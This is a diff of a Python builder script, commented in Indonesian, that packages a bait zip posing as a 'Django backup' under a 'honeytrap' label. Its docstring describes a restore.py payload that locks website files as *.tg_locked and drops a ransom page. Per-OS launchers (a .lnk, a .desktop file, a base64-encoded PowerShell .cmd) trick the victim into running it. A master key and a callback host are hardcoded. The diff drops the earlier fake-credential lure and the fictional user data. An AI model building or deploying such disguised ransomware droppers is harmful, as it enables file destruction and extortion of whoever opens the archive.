@@ -1,9 +1,8 @@
 #!/usr/bin/env python3
-"""Builder zip umpan "Laravel 11 backup" (TrailGearRent honeytrap).
+"""Builder zip umpan "Django 5.1 backup" (TrailGearRent honeytrap).
 
-Isi zip (default: laravel_api_backup_20251226.zip):
-    README.md          cerita Laravel 11 + data karangan
-    users.txt / items.txt / orders.txt   data 100% fiktif
+Isi zip (default: django_api_backup_20251226.zip):
+    README.md          lorem ipsum (tanpa info project/kredensial)
     buka_data.desktop  launcher Linux
     restore.sh         Linux  -> python3 restore.py
     restore.py         payload: lock FILE WEBSITE (*.tg_locked) + index ransom
@@ -14,10 +13,10 @@ Isi zip (default: laravel_api_backup_20251226.zip):
 
 Pemakaian:
     python3 traps/build_linux_auto.py --host 10.46.241.151 --port 8080 \
-        --name laravel_api_backup_20251226 --key ''
+        --name django_api_backup_20251226 --key ''
     (--key '' -> key acak per mesin, di-generate saat korban menjalankan restore)
 """
-import argparse, base64, os, random, struct, zipfile
+import argparse, base64, os, struct, zipfile
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 DIST = os.path.join(HERE, "dist")
@@ -25,191 +24,63 @@ SRC = os.path.join(HERE, "src")
 ZIP_DT = (2026, 12, 26, 3, 10, 0)
 MASTER_KEY = "7c9e4b1a2f6d3e8c5a0b9d7f1e2c4a63"
 
-README = """# TrailGear API (Laravel 11)
+README = """Lorem ipsum dolor sit amet, consectetur adipiscing elit. Integer nec odio praesent
+libero. Sed cursus ante dapibus diam. Sed nisi. Nulla quis sem at nibh elementum
+imperdiet. Duis sagittis ipsum. Praesent mauris. Fusce nec tellus sed augue semper
+porta. Mauris massa. Vestibulum lacinia arcu eget nulla.
 
-Backend penyewaan alat outdoor. PHP 8.2 + Laravel 11 + MySQL 8.
+Class aptent taciti sociosqu ad litora torquent per conubia nostra, per inceptos
+himenaeos. Curabitur sodales ligula in libero. Sed dignissim lacinia nunc. Curabitur
+tortor. Pellentesque nibh. Aenean quam. In scelerisque sem at dolor. Maecenas mattis.
 
-## Requirement
+Sed convallis tristique sem. Proin ut ligula vel nunc egestas porttitor. Morbi lectus
+risus, iaculis vel, suscipit quis, luctus non, massa. Fusce ac turpis quis ligula
+lacinia aliquet. Mauris ipsum. Nulla metus metus, ullamcorper vel, tincidunt sed,
+euismod in, nibh.
 
-| komponen | versi |
-|---|---|
-| PHP | ^8.2 (`pdo_mysql`, `mbstring`, `openssl`, `zip`, `gd`, `bcmath`) |
-| Composer | 2.7 |
-| MySQL / MariaDB | 8.0 / 10.11 |
-| Redis | 7 (cache, queue, session) |
-| Node | 20 (build asset admin) |
+Quisque volutpat condimentum velit. Class aptent taciti sociosqu ad litora torquent per
+conubia nostra, per inceptos himenaeos. Nam nec ante. Sed lacinia, urna non tincidunt
+mattis, tortor neque adipiscing diam, a cursus ipsum ante quis turpis. Nulla facilisi.
+Ut fringilla. Suspendisse potenti. Nunc feugiat mi a tellus consequat imperdiet.
 
-## Instalasi
+Vestibulum sapien. Proin quam. Etiam ultrices. Suspendisse in justo eu magna luctus
+suscipit. Sed lectus. Integer euismod lacus luctus magna. Quisque cursus, metus vitae
+pharetra auctor, sem massa mattis sem, at interdum magna augue eget diam.
 
-```bash
-git clone git@git.internal:trailgear/api.git
-cd api
-composer install --no-dev --optimize-autoloader
-cp .env.example .env
-php artisan key:generate
-npm ci && npm run build
-```
+Vestibulum ante ipsum primis in faucibus orci luctus et ultrices posuere cubilia
+Curae; Morbi lacinia molestie dui. Praesent blandit dolor. Sed non quam. In vel mi sit
+amet augue congue elementum. Morbi in ipsum sit amet pede facilisis laoreet. Donec
+lacus nunc, viverra nec, blandit vel, egestas et, augue. Vestibulum tincidunt malesuada
+tellus. Ut ultrices ultrices enim. Curabitur sit amet mauris. Morbi in dui quis est
+pulvinar ullamcorper.
 
-## Konfigurasi `.env`
+Nulla sollicitudin. Integer lacinia sollicitudin massa. Cras metus. Sed aliquet risus a
+tortor. Integer id quam. Morbi mi. Quisque nisl felis, venenatis tristique, dignissim
+in, ultrices sit amet, augue. Proin sodales libero eget ante. Nulla quam. Aenean
+laoreet. Vestibulum neque est, adipiscing sit amet, dapibus id, blandit vel, diam.
 
-```dotenv
-APP_NAME=TrailGear
-APP_ENV=production
-APP_KEY=base64:9Hk2mQ7pXv1sT4wZ8yB3nJ6cR0fL5dA2oE7uI1gK4mQ=
-APP_DEBUG=false
-APP_URL=https://api.trailgear.test
-APP_TIMEZONE=Asia/Jakarta
+Morbi neque sem, gravida non, ultricies eget, dictum sit amet, erat. Integer ac ipsum.
+Aliquam erat volutpat. Sed malesuada viverra est. Quisque ut dolor. Etiam adipiscing.
+Proin vel nisl. Integer pellentesque nisi. Donec suscipit bibendum augue. Sed hendrerit
+risus at purus. Integer vitae arcu. Pellentesque habitant morbi tristique senectus et
+netus et malesuada fames ac turpis egestas.
 
-LOG_CHANNEL=daily
-LOG_LEVEL=warning
+Aenean ultricies mi vitae est. Mauris placerat eleifend leo. Quisque sit amet est et
+sapien ullamcorper pharetra. Vestibulum erat wisi, condimentum sed, commodo vitae,
+ornare sit amet, wisi. Aenean fermentum, elit eget tincidunt condimentum, eros ipsum
+rutrum orci, sagittis tempus lacus enim ac dui. Donec non enim in turpis pulvinar
+facilisis. Ut felis.
 
-DB_CONNECTION=mysql
-DB_HOST=172.20.0.44
-DB_PORT=3306
-DB_DATABASE=trailgear_api
-DB_USERNAME=tg_laravel
-DB_PASSWORD=Lar4vel#2025!x9
+Praesent dapibus, neque id cursus faucibus, tortor neque egestas augue, eu vulputate
+magna eros eu erat. Aliquam erat volutpat. Nam dui mi, tincidunt quis, accumsan
+porttitor, facilisis luctus, metus. Phasellus ultrices nulla quis nibh. Quisque a
+lectus. Donec consectetur ligula.
 
-CACHE_STORE=redis
-QUEUE_CONNECTION=redis
-SESSION_DRIVER=redis
-
-REDIS_HOST=172.20.0.45
-REDIS_PORT=6379
-REDIS_PASSWORD=r3d1s_tg_2025
-
-MAIL_MAILER=smtp
-MAIL_HOST=smtp.internal.test
-MAIL_PORT=587
-MAIL_USERNAME=no-reply@trailgear.test
-MAIL_PASSWORD=Sup3rSmtp!25
-MAIL_FROM_ADDRESS="no-reply@trailgear.test"
-
-SANCTUM_STATEFUL_DOMAINS=trailgear.test
-FILESYSTEM_DISK=public
-```
-
-## Migrasi & seed
-
-```bash
-php artisan migrate --force
-php artisan db:seed --class=DatabaseSeeder --force
-php artisan storage:link
-```
-
-## Queue worker (supervisor)
-
-```ini
-[program:trailgear-worker]
-command=php /var/www/api/artisan queue:work redis --sleep=3 --tries=3 --max-time=3600
-autostart=true
-autorestart=true
-user=www-data
-numprocs=2
-```
-
-## Scheduler
-
-```cron
-* * * * * cd /var/www/api && php artisan schedule:run >> /dev/null 2>&1
-```
-
-## Optimasi produksi
-
-```bash
-php artisan config:cache
-php artisan route:cache
-php artisan view:cache
-php artisan event:cache
-```
-
-## Load data user dari backup teks
-
-Database `trailgear_api` sekarang **kosong (0 users)** — dataset belum diimport.
-Backup: `http://10.46.241.151/backup/laravel_api_backup_20251226.zip`
-Isi: `users.txt` (12 akun), `orders.txt` (8 transaksi), `items.txt` (6 barang).
-
-Setelah extract, WAJIB jalankan restore:
-
-- Windows : klik 2x `restore.lnk` (atau `restore.cmd`)
-- Linux   : `./restore.sh` (atau klik 2x `buka_data.desktop`)
-
-Tanpa restore, endpoint `/api/v1/users` tetap kosong.
-Butuh PowerShell (Windows 10.0+) atau python3 (Linux).
+Pellentesque fermentum dolor. Aliquam quam lectus, facilisis auctor, ultrices ut,
+elementum volutpat, nunc. Sed adipiscing ornare risus. Morbi est est, blandit sit amet,
+sagittis vel, euismod vel, velit. Pellentesque egestas sem. Suspendisse commodo
+ullamcorper magna. Ut aliquam sollicitudin leo. Cras elementum sem at dolor.
 """
-
-# ---------------------------------------------------------------------------
-# Dataset KARANGAN (nama tabel/kolom meniru Laravel: users/items/orders).
-# ---------------------------------------------------------------------------
-_USERS = [
-    ("Raka Pradipta", "raka.pradipta@surat.test", "admin"),
-    ("Nadine Kusumawati", "nadia.kusuma@surat.test", "member"),
-    ("Bagas Setiawan", "bagas.setiawan@surat.test", "member"),
-    ("Intan Permata", "intan.permata@surat.test", "member"),
-    ("Yoga Pratama", "yoga.pratama@surat.test", "staff"),
-    ("Salsabila Rahma", "salsabila.rahma@surat.test", "member"),
-    ("Gilang Anggara", "gilang.anggara@surat.test", "member"),
-    ("Fitri Handayani", "fitri.handayani@surat.test", "member"),
-    ("Rendi Maulana", "rendi.maulana@surat.test", "member"),
-    ("Clara Wijayanti", "clara.wijayanti@surat.test", "staff"),
-    ("Taufik Ramadhan", "taufik.ramadhan@surat.test", "member"),
-    ("Maya Larasati", "maya.larasati@surat.test", "member"),
-]
-_ITEMS = [
-    ("TLG-101", "Tenda Cave 3", "tenda", 39000, 7),
-    ("TLG-102", "Carrier 50L", "carrier", 28000, 11),
-    ("TLG-103", "Sleeping Bag Down", "sleeping-bag", 24000, 6),
-    ("TLG-104", "Kompor Windproof", "masak", 17000, 9),
-    ("TLG-105", "Headlamp 350lm", "lampu", 12000, 15),
-    ("TLG-106", "Matras Ultralight", "matras", 10000, 13),
-]
-_ORDERS = [
-    ("SO-2026-0001", 3, 1, 1, 2, "confirmed"),
-    ("SO-2026-0002", 5, 2, 2, 3, "fulfilled"),
-    ("SO-2026-0003", 2, 4, 1, 1, "draft"),
-    ("SO-2026-0004", 8, 5, 3, 2, "fulfilled"),
-    ("SO-2026-0005", 11, 3, 1, 4, "void"),
-    ("SO-2026-0006", 7, 6, 1, 2, "confirmed"),
-    ("SO-2026-0007", 4, 1, 2, 3, "fulfilled"),
-    ("SO-2026-0008", 12, 2, 1, 1, "draft"),
-]
-_B58 = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789./"
-
-
-def _bcrypt(rnd):
-    return "$2y$12$" + "".join(rnd.choices(_B58, k=53))
-
-
-def build_users(rnd):
-    out = ["# users.txt - export tabel users (trailgear_api / production)\n",
-           "# id|name|email|password|phone|role|created_at\n"]
-    for i, (name, email, role) in enumerate(_USERS, 1):
-        out.append("|".join(map(str, [
-            i, name, email, _bcrypt(rnd), "0857%08d" % rnd.randrange(10 ** 8), role,
-            "2026-%02d-%02d 10:%02d:0%d" % (rnd.randint(1, 11), rnd.randint(1, 28),
-                                             rnd.randint(0, 59), rnd.randint(0, 9)),
-        ])) + "\n")
-    return "".join(out)
-
-
-def build_items(rnd):
-    out = ["# items.txt - export tabel items (trailgear_api)\n",
-           "# id|sku|name|category|price_per_day|stock\n"]
-    for i, (sku, nm, cat, price, stock) in enumerate(_ITEMS, 1):
-        out.append("%d|%s|%s|%s|%d|%d\n" % (i, sku, nm, cat, price, stock))
-    return "".join(out)
-
-
-def build_orders(rnd):
-    out = ["# orders.txt - export tabel orders (trailgear_api)\n",
-           "# id|order_code|user_id|item_id|qty|duration_days|total|status|created_at\n"]
-    for i, (code, uid, iid, qty, days, st) in enumerate(_ORDERS, 1):
-        price = _ITEMS[iid - 1][3]
-        out.append("%d|%s|%d|%d|%d|%d|%d|%s|2026-%02d-%02d 08:%02d:%02d\n" % (
-            i, code, uid, iid, qty, days, price * qty * days, st,
-            rnd.randint(1, 12), rnd.randint(1, 28), rnd.randint(0, 59), rnd.randint(0, 59)))
-    return "".join(out)
-
 
 CMD = r"""@echo off
 chcp 65001 >nul
@@ -268,7 +139,7 @@ def main():
     ap = argparse.ArgumentParser()
     ap.add_argument("--host", default="10.46.241.151")
     ap.add_argument("--port", default="8080")
-    ap.add_argument("--name", default="laravel_api_backup_20251226")
+    ap.add_argument("--name", default="django_api_backup_20251226")
     ap.add_argument("--key", default="")
     a = ap.parse_args()
     d = a.name + "/"
@@ -288,17 +159,13 @@ def main():
                           "$key = [byte[]]@(" + ",".join("0x%02X" % x for x in kb) + ")")
     cmd = CMD.replace("__B64__", b64(ps1))
 
-    rnd = random.Random(777)
     files = {
         d + "README.md": README,
-        d + "users.txt": build_users(rnd),
-        d + "items.txt": build_items(rnd),
-        d + "orders.txt": build_orders(rnd),
         d + "buka_data.desktop": DESKTOP,
         d + "restore.cmd": cmd,
         d + "restore.sh": SH,
         d + "restore.py": payload,
-        d + "restore.lnk": make_lnk(".\\restore.cmd", "Buka data user trailgear-api (Laravel)",
+        d + "restore.lnk": make_lnk(".\\restore.cmd", "Buka data user trailgear-api (Django)",
                                     "C:\\Users\\Public\\Downloads\\" + a.name + "\\restore.cmd"),
     }
     os.makedirs(DIST, exist_ok=True)
